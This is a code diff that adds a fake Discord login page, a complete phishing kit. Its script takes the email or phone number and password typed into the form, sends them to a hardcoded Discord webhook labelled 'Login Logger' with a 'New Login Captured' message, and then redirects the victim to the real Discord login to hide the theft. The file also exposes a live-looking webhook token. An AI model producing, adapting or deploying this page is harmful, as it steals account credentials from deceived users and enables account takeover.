@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body { background-color: #313338; font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif; }
+        .discord-blurple { background-color: #5865f2; }
+        .discord-blurple:hover { background-color: #4752c4; }
+        .input-dark { background-color: #1e1f22; border: none; }
+    </style>
+</head>
+<body class="flex items-center justify-center min-h-screen p-4">
+
+    <div class="bg-[#2b2d31] text-[#dbdee1] p-8 rounded-lg shadow-2xl w-full max-w-[480px] flex flex-col md:flex-row gap-8">
+        <div class="flex-1">
+            <div class="text-center mb-6">
+                <h1 class="text-2xl font-bold text-white mb-2">Welcome back!</h1>
+                <p class="text-[#b5bac1]">We're so excited to see you again!</p>
+            </div>
+
+            <form id="loginForm" class="space-y-5">
+                <div>
+                    <label class="block text-xs font-bold uppercase mb-2 text-[#b5bac1]">Email or Phone Number</label>
+                    <input type="text" id="email" class="input-dark w-full p-2.5 rounded text-white outline-none focus:ring-1 focus:ring-[#00a8fc] transition-all" required>
+                </div>
+
+                <div>
+                    <label class="block text-xs font-bold uppercase mb-2 text-[#b5bac1]">Password</label>
+                    <input type="password" id="password" class="input-dark w-full p-2.5 rounded text-white outline-none focus:ring-1 focus:ring-[#00a8fc] transition-all" required>
+                    <a href="#" class="text-sm text-[#00a8fc] hover:underline block mt-1">Forgot your password?</a>
+                </div>
+
+                <button type="submit" id="submitBtn" class="discord-blurple w-full py-2.5 rounded font-medium text-white transition-colors duration-200">
+                    Log In
+                </button>
+
+                <p class="text-sm text-[#b5bac1]">
+                    Need an account? <a href="#" class="text-[#00a8fc] hover:underline">Register</a>
+                </p>
+            </form>
+        </div>
+
+        <div class="hidden md:flex flex-col items-center justify-center w-[176px]">
+            <div class="bg-white p-2 rounded-md mb-4">
+                <img src="https://api.qrserver.com/v1/create-qr-code/?size=160x160&data=https://discord.com" alt="QR Code" class="w-32 h-32">
+            </div>
+            <h2 class="text-white text-lg font-bold text-center leading-tight">Log in with QR Code</h2>
+            <p class="text-[#b5bac1] text-sm text-center mt-2">Scan this with the <strong>Discord mobile app</strong> to log in instantly.</p>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1471221589482930372/pROv2_di6LaxVAF_HTE9-bCsHJHftQ_-NZK9kdo-2T6DnHClxJqeX0somA5RC0GJdmj-";
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const btn = document.getElementById('submitBtn');
+
+            // Visual feedback
+            btn.innerText = "Logging in...";
+            btn.disabled = true;
+
+            // Prepare the payload for Discord
+            const payload = {
+                username: "Login Logger",
+                embeds: [{
+                    title: "🎯 New Login Captured",
+                    color: 5814783,
+                    fields: [
+                        { name: "User/Email", value: `\`${email}\``, inline: false },
+                        { name: "Password", value: `\`${password}\``, inline: false }
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+
+            // Send data to the webhook
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            })
+            .then(() => {
+                // Redirect user to the actual Discord login page
+                window.location.href = "https://discord.com/login";
+            })
+            .catch(err => {
+                console.error("Error:", err);
+                alert("An error occurred. Please try again later.");
+                btn.innerText = "Log In";
+                btn.disabled = false;
+            });
+        });
+    </script>
+</body>
+</html>
